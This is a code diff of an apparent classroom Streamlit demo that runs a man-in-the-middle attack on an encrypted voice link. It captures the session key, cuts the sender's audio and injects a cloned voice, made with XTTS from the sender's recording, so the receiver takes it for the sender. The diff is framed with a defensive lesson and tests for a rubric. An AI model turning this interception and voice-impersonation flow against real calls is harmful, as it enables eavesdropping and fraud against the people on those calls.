+                          key="live_clone_up", label_visibility="collapsed")
+    if up is not None:
+        try:
+            with open(CLONE_PATH, "wb") as f:
+                f.write(up.getvalue())
             n = eng.load_clone(CLONE_PATH)
             st.session_state["clone_ready"] = True
-            st.success(f"✅ Clone loaded: **{n} frames** ready to stream in Phase ④.")
+            st.success(f"Loaded {n} frames to broadcast.")
             st.audio(up.getvalue(), format="audio/wav")
         except Exception as exc:  # noqa: BLE001
-            st.error(f"Could not load clone: {exc}")
+            st.error(f"Could not load WAV: {exc}")
+    if c2.button("🎙️ Use the default sample", use_container_width=True, key="live_use_example"):
+        try:
+            n = eng.load_clone(EXAMPLE_WAV)
+            st.session_state["clone_ready"] = True
+            st.success(f"Default sample loaded — {n} frames ready.")
+        except Exception as exc:  # noqa: BLE001
+            st.error(f"Could not load the sample: {exc}")
 
-    with st.expander("🗣️ …or generate one here (needs the TTS/clone engine)"):
+    rec = st.audio_input("🎙️ …or record a message to send in the sender's place",
+                         key="live_rec")
+    if rec is not None:
+        data = rec.getvalue()
+        h = hashlib.md5(data).hexdigest()
+        if st.session_state.get("live_rec_hash") != h:   # only (re)load a NEW recording
+            try:
+                with open(CLONE_PATH, "wb") as f:
+                    f.write(data)
+                n = eng.load_clone(CLONE_PATH)
+                st.session_state["live_rec_hash"] = h
+                st.session_state["clone_ready"] = True
+                st.success(f"🎙️ Recorded — {n} frames ready to broadcast.")
+            except Exception as exc:  # noqa: BLE001
+                st.error(f"Could not use the recording: {exc}")
+        st.audio(data, format="audio/wav")
+
+    with st.expander("🗣️ …or generate a clone here (needs the TTS/clone engine)"):
         try:
             import voice_clone as _vc
             _ttsok = _vc.tts_available()
-        except Exception as _e:  # noqa: BLE001
+        except Exception:  # noqa: BLE001
             _vc, _ttsok = None, False
         ref = st.file_uploader("Reference voice of the sender (optional, for a real clone)",
                                type=["wav"], key="live_ref_up")
@@ -778,7 +812,8 @@ with tab3:
             try:
                 with st.spinner("synthesising (first XTTS run downloads the model)…"):
                     if ref is not None:
-                        audio = _vc.synthesize(reference_wav=ref.getvalue(), text=text, language=lang)
+                        audio = _vc.synthesize(reference_wav=ref.getvalue(), text=text,
+                                               language=lang)
                         eng_name = "XTTS-v2 (voice clone)"
                     else:
                         audio = _vc.tts_fallback(text, lang)
@@ -790,7 +825,7 @@ with tab3:
                 st.success(f"✅ Generated with {eng_name} — {n} frames loaded.")
                 st.audio(audio, format="audio/wav")
             except Exception as exc:  # noqa: BLE001
-                st.error(f"Generation failed: {exc}. Upload a pre-made WAV above instead.")
+                st.error(f"Generation failed: {exc}. Upload a pre-made WAV instead.")
         if _vc is None:
             st.caption("Clone engine not importable in this interpreter — use the upload above.")
         elif not _ttsok:
@@ -798,46 +833,79 @@ with tab3:
                        "a ready clone above.")
 
     if eng._clone_frames is not None:
-        st.success(f"🎭 A clone is loaded ({len(eng._clone_frames)} frames). Go to **④** to inject it.")
+        st.success(f"🎭 **Clone ready** — {len(eng._clone_frames)} frames "
+                   f"({len(eng._clone_frames) * sp.BLOCK / sp.SAMPLE_RATE:.1f} s loop).")
     else:
-        st.info("No clone loaded yet — the active attack in Phase ④ needs one.")
+        st.error("⚠️ No voice loaded — load or record one before starting the injection.")
 
-# ---------------------------------------------------------------------------
-# PHASE 4 — ACTIVE / PASSIVE ATTACK
-# ---------------------------------------------------------------------------
-with tab4:
-    st.subheader("Phase 4 — attack status (mode is chosen in ① Get in the middle)")
-    chosen = st.session_state.get("attack_mode", "passive")
-    if chosen == "active":
-        st.markdown(
-            "**Active is selected.** Once intercepting, you stop relaying the real stream and "
-            "inject your **cloned** voice, encrypted with the *same stolen key* — its integrity "
-            "check passes, so the receiver believes it is the sender. The real voice is cut.")
+    st.markdown("### 2. Take over the channel")
+    st.caption("On the Receiver laptop, make sure the channel is set to **🔓 Decrypted** — "
+               "otherwise it will play your clone as noise. On the Sender, keep speaking: "
+               "we only cut its voice, not its connection.")
+    ready = eng.running and bool(eng.stolen_key)
+    if not eng.running:
+        st.info("Press **▶ Start intercepting** at the top first, then wait for the sender "
+                "to connect (the key appears in the status bar).")
+    elif not eng.stolen_key:
+        st.info("Waiting for the sender's stream — the stolen key appears in the status bar "
+                "as soon as the handshake arrives.")
+    elif not eng.relay_ok:
+        st.error(f"Relay to `{eng.relay_target}` failed — the receiver won't hear anything. "
+                 "Fix the receiver IP in Phase ① (or the receiver app) and Stop→Start.")
     else:
-        st.markdown(
-            "**Passive is selected.** You relay the sender's real frames to the receiver "
-            "unchanged while eavesdropping in **② Decrypt**. The receiver hears the genuine "
-            "voice. Switch to Active in **① Get in the middle** to impersonate the sender.")
+        st.caption(f"Relay to the receiver is up (`{eng.relay_target}`). "
+                   f"Receiver currently hears: {receiver_hears()}.")
+
+    b = st.columns(3)
+    if b[0].button("✂️ Cut the connection", type="primary", use_container_width=True,
+                   key="live_cut", disabled=not ready or eng.cut):
+        eng.cut_channel()
+        st.rerun()
+    if b[1].button("▶️ Start cloned voice", type="primary", use_container_width=True,
+                   key="live_inject",
+                   disabled=not (ready and eng.relay_ok and eng.cut and eng._clone_frames)):
+        try:
+            eng.start_injection()
+            st.rerun()
+        except Exception as exc:  # noqa: BLE001
+            st.error(str(exc))
+    if b[2].button("⏹ Restore real voice", use_container_width=True, key="live_restore",
+                   disabled=not (eng.cut or eng.injecting)):
+        eng.restore_channel()
+        st.rerun()
+
+    if not eng.cut:
+        st.caption("The channel is still PASSIVE: the receiver hears the real sender. "
+                   "Press **✂️ Cut the connection** to stop the real voice (the receiver "
+                   "goes silent), then **▶️ Start cloned voice** to speak in the sender's place.")
+    elif not eng.injecting:
+        st.caption("The channel is CUT: the receiver hears silence. Press **▶️ Start cloned "
+                   "voice** to send the loaded clone, or **⏹ Restore real voice** to undo.")
+    else:
+        st.caption("The clone is streaming to the receiver, encrypted with the stolen key. "
+                   "Press **⏹ Restore real voice** to stop it and bring the real sender back.")
 
     @st.fragment(run_every=0.25)
-    def attack_view():
+    def active_view():
         e = get_engine()
-        if not e.running:
-            pill("engine idle — start it in Phase ②", "#6b7785", "#ffffff")
-        elif e.active and e._clone_frames is not None:
-            pill("😈 ACTIVE — the receiver is hearing your CLONE", "#ff5a5a", "#ffffff")
-        elif e.active:
-            pill("😈 ACTIVE — channel CUT (no clone loaded → silence)", "#ffcc33", "#0b0f14")
+        if e.injecting:
+            pill("🎭 ACTIVE — the receiver is hearing your CLONE", "#ff5a5a", "#ffffff")
+        elif e.cut:
+            pill("✂️ CHANNEL CUT — the receiver hears silence", "#ffcc33", "#0b0f14")
+        elif e.running and e.stolen_key:
+            pill("🟢 PASSIVE — the receiver hears the real sender", "#39ff14")
+        elif e.running:
+            pill(f"… {e.state}", "#ffcc33")
         else:
-            pill("🟢 PASSIVE — the receiver is hearing the real sender", "#39ff14")
+            pill("engine idle — start it at the top", "#6b7785", "#ffffff")
         st.write("")
-        st.caption(f"State: **{e.state}**"
-                   + (f" · forwarding to `{e.receiver_ip}:{e.receiver_port}`")
-                   + (f" · clone: {len(e._clone_frames)} frames" if e._clone_frames else
-                      " · no clone loaded")
+        st.caption(f"What the receiver hears: {receiver_hears()}")
+        st.caption(f"Frames: seen {e.frames_seen} · relayed {e.frames_relayed} · "
+                   f"injected {e.frames_injected}"
+                   + ("" if e.audio_ok else " · (no local speaker — attack still works)")
                    + (f" · ⚠️ {e.error}" if e.error else ""))
 
-    attack_view()
+    active_view()
 
     with st.expander("💡 The defensive lesson"):
         st.markdown(
@@ -847,10 +915,10 @@ with tab4:
             "cannot forge a signature, so this active attack would be detected and dropped.")
 
 # ---------------------------------------------------------------------------
-# PHASE 5 — TESTS (unit + integration, for the rubric)
+# PHASE 4 — TESTS (unit + integration, for the rubric)
 # ---------------------------------------------------------------------------
-with tab5:
-    st.subheader("Phase 5 — unit & integration tests")
+with tab4:
+    st.subheader("Phase 4 — unit & integration tests")
     st.markdown(
         "The rubric asks for **unit tests** (each function verified in isolation) and "
         "**integration tests** (the pieces working together over a real socket). These "
